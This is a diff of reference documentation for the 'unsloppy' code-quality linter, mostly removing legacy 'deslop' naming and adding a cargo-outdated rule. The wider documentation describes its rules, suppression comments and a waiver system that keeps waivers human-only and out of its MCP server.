+- **How to fix:** Destructure every field of DTO types listed in `wire_dto_types` in `unsloppy.toml` explicitly without `..`.
 
 ##### `WIRE_STRINGLY_JSON_SCRAPE`
 - **Severity:** `warning` · **Language:** `cross-wire` · **Layer:** `D0-static`
@@ -1407,7 +1421,7 @@ Configure `wire_dto_types` and `wire_client_dirs` in `unsloppy.toml` / `deslop.t
 - **Severity:** `error` · **Language:** `cross-wire` · **Layer:** `D0-static`
 - **Summary:** Frontend code calls `fetch("/api/...")` outside the configured typed transport client directory.
 - **Why it matters:** Ad-hoc `fetch` calls bypass shared request/response types, auth headers, and error normalization.
-- **How to fix:** Route backend API calls through your typed client module inside a directory listed in `wire_client_dirs` in `deslop.toml`.
+- **How to fix:** Route backend API calls through your typed client module inside a directory listed in `wire_client_dirs` in `unsloppy.toml`.
 
 ##### `WIRE_ORPHAN_EVENT_TOPIC`
 - **Severity:** `warning` · **Language:** `cross-wire` · **Layer:** `D0-static`
@@ -1418,7 +1432,7 @@ Configure `wire_dto_types` and `wire_client_dirs` in `unsloppy.toml` / `deslop.t
 ###### Examples (`WIRE_*`)
 
 ```toml
-# unsloppy.toml / deslop.toml
+# unsloppy.toml
 wire_dto_types = ["SessionEvent"]
 wire_client_dirs = ["web/api"]
 ```
@@ -1440,6 +1454,9 @@ source.addEventListener("turn_finished", onTurn); // backend only emits "turn_co
 import { getTurns } from "../api/client";
 source.addEventListener("turn_completed", onTurn);
 ```
+
+</Tab>
+</Tabs>
 
 ---
 
@@ -1518,11 +1535,12 @@ When `.tokensave/` and `tokensave` exist, `unsloppy` invokes `tokensave quality-
 
 ### 3.5 Rust Ecosystem & Deep Companions (`CARGO_*`, `RUST_ANYTHING_*`, `FAST_ANYTHING_*`)
 
-Collected automatically from cached state files under `.unsloppy/` (or `.deslop/`) or `mutants.out/missed.txt`, and executed live when `UNSLOPPY_DEEP_FINDINGS=1` (`crates/engine/src/companion_rust_ecosystem.rs` and `companion_deep_tools.rs`):
+Collected automatically from cached state files under `.unsloppy/` or `mutants.out/missed.txt`, and executed live when `UNSLOPPY_DEEP_FINDINGS=1` (`crates/engine/src/companion_rust_ecosystem.rs` and `companion_deep_tools.rs`):
 
 | Rule ID | Tool / Source | Layer | Severity | Cached State / Live Command |
-|---|---|---|---|---|
+| --- | --- | --- | --- | --- |
 | `CARGO_AUDIT_<ADVISORY>` / `CARGO_AUDIT_<KIND>` | `cargo-audit` | `BuildD1` | `error` (vuln) / `warning` (yanked/unmaintained) | `.unsloppy/cargo-audit.json` or `cargo audit --json` |
+| `CARGO_OUTDATED_DEPENDENCY` | `cargo-outdated` | `BuildD1` | `warning` | `.unsloppy/cargo-outdated.json` or `cargo outdated --workspace --root-deps-only --format json` |
 | `CARGO_VET_UNAUDITED_CRATE` | `cargo-vet` | `BuildD1` | `error` | `.unsloppy/cargo-vet.json` or `cargo vet --locked --output-format json` (when `supply-chain/config.toml` exists) |
 | `CARGO_HAKARI_VERIFY_DRIFT` | `cargo-hakari` | `BuildD1` | `warning` | Live `cargo hakari verify` (when `.config/hakari.toml` exists & `UNSLOPPY_DEEP_FINDINGS=1`) |
 | `CARGO_GEIGER_UNSAFE_USED` | `cargo-geiger` | `BuildD1` | `warning` | `.unsloppy/cargo-geiger.json` or `cargo geiger --output-format Json` |
@@ -1538,7 +1556,7 @@ Collected automatically from cached state files under `.unsloppy/` (or `.deslop/
 
 ## 4. Custom Rules Cookbook (`[[custom_rules]]`)
 
-Define project-specific forbidden-substring guardrails in `unsloppy.toml` (or legacy `deslop.toml`). Custom rules are parsed in `crates/schema/src/custom_rule.rs` with strict validation (`#[serde(deny_unknown_fields)]`) and evaluated on non-comment production lines (`FileScope::Production`, `!is_manifest`) in `crates/scan/src/rules/mod.rs`.
+Define project-specific forbidden-substring guardrails in `unsloppy.toml`. Custom rules are parsed in `crates/schema/src/custom_rule.rs` with strict validation (`#[serde(deny_unknown_fields)]`) and evaluated on non-comment production lines (`FileScope::Production`, `!is_manifest`) in `crates/scan/src/rules/mod.rs`.
 
 ### Schema Reference (`crates/schema/src/custom_rule.rs`)
 
@@ -1639,7 +1657,7 @@ Choose the narrowest mechanism that fits the invariant. All suppression paths be
 
 ### Inline Comment Suppressions (Line & File Scope)
 
-Place an inline comment as a real line comment (`//` in Rust/Go/TS/JS or `#` in YAML/shell/Python; doc comments `///` and `//!` are ignored; legacy `deslop:allow` and `deslop:allow-file` prefixes remain supported):
+Place an inline comment as a real line comment (`//` in Rust/Go/TS/JS or `#` in YAML/shell/Python; doc comments `///` and `//!` are ignored):
 
 - **Line scope**: `// unsloppy:allow <RULE_ID> reason="..."` suppresses matching findings on the comment's own line or the immediately following line.
 - **File scope**: `// unsloppy:allow-file <RULE_ID> reason="..."` suppresses all matching findings for `<RULE_ID>` anywhere in that file (including companion rules like `DESLOPFY_*` or `DESLOP_PLEASE_*`).
@@ -1687,6 +1705,6 @@ unsloppy waivers check           # fail if any waiver is expired, stale, or malf
 - **Expiration & staleness (`crates/policy/src/waiver.rs` & `waiver_codec.rs`)**:
   - `expires_on` uses strict `YYYY-MM-DD` format; once past `today_ymd`, the waiver stops suppressing findings and emits `CORE_EXPIRED_WAIVER` (`error`).
   - Non-expired waivers matching zero findings or targeting a missing/renamed file emit `CORE_STALE_WAIVER` (`warning`).
-  - Malformed `.unsloppy/waivers.json` (or `.deslop/waivers.json`) files emit `CORE_INVALID_WAIVER_FILE` (`error`), and invalid individual entries emit `CORE_TRIVIAL_WAIVER` (`error`).
+  - Malformed `.unsloppy/waivers.json` files emit `CORE_INVALID_WAIVER_FILE` (`error`), and invalid individual entries emit `CORE_TRIVIAL_WAIVER` (`error`).
 - **Receipt tainting (`crates/report/src/builder.rs`)**: Active inline or project waivers (`waived_count > 0`), expired waivers (`expired_waivers > 0`), skipped/degraded steps, dirty git working trees, and production `unsafe` blocks mark `VerificationReceipt.tainted = true` with human-readable `taint_reasons` until resolved.
 - **Human-only enforcement (`crates/mcp/src/tools.rs`)**: Waivers are intentionally **excluded from the MCP server**. `list_tools` omits `unsloppy_waive`, and calling `unsloppy_waive` directly returns `isError: true` instructing the AI agent to ask a human operator to run `unsloppy waive` in the CLI.
